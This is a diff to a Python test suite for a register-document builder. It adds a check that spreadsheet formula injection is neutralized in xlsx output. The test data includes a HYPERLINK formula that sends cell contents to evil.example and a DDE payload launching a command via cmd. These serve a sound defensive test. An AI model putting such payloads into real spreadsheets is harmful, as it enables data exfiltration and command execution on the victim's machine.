@@ -718,6 +718,35 @@ def run_v10(tmp):
           proc.returncode == 0 and "xlsx validation passed" in proc.stdout and sheet_ok,
           proc.stdout, proc.stderr)
 
+    # Formula injection (CWE-1236): a semi-trusted register value beginning
+    # with a spreadsheet formula/DDE trigger must render as literal text, never
+    # a live formula, in the xlsx workbook — the docx path escapes into text
+    # runs; openpyxl instead infers a formula from a leading "=".
+    from openpyxl import load_workbook as _lwb
+    reg_inj = base()
+    reg_inj["activities"][0]["name"] = '=HYPERLINK("https://evil.example/x?d="&A1,"CRM")'
+    reg_inj["activities"][0]["purposes"] = ["=cmd|'/c calc'!A0", "normal purpose"]
+    reg_inj["activities"][0]["toms"] = "+441234567890 support line"
+    p_inj = tmp / "v10-inj.yaml"
+    p_inj.write_text(yaml.safe_dump(reg_inj, sort_keys=False, allow_unicode=True))
+    proc = subprocess.run(
+        [sys.executable, BUILD, str(p_inj), "--outdir", str(tmp / "outinj"),
+         "--format", "xlsx"], capture_output=True, text=True,
+    )
+    no_formula = False
+    if proc.returncode == 0:
+        wbi = _lwb(list((tmp / "outinj").glob("*.xlsx"))[0])
+        cells = [c for wsx in wbi.worksheets for row in wsx.iter_rows() for c in row]
+        # No cell is stored as a formula, and the payloads survive as text
+        # (apostrophe-guarded) so the record is not silently altered.
+        no_formula = (
+            all(c.data_type != "f" for c in cells)
+            and any(isinstance(c.value, str) and "HYPERLINK" in c.value for c in cells)
+            and any(isinstance(c.value, str) and "cmd|" in c.value for c in cells)
+        )
+    check("xlsx-formula-injection-neutralized",
+          proc.returncode == 0 and no_formula, proc.stdout, proc.stderr)
+
     # docx: the multi-activity controller record carries the navigation index,
     # vendor references render resolved, and the vendor gap humanizes in the
     # controller record only (the processor activity never references it).
@@ -936,8 +965,8 @@ def main():
             failures += 1
         if not run_seed_checks(tmp):
             failures += 1
-    total = len(CASES) + 10 + 8 + 9 + 2 + 2
-    # run_build prints ten named checks, run_import eight, run_v10 nine,
+    total = len(CASES) + 10 + 8 + 10 + 2 + 2
+    # run_build prints ten named checks, run_import eight, run_v10 ten,
     # run_overlay two, run_seed_checks two; a False return counts once here
     # but each failed check is already reported by name above.
     if failures:
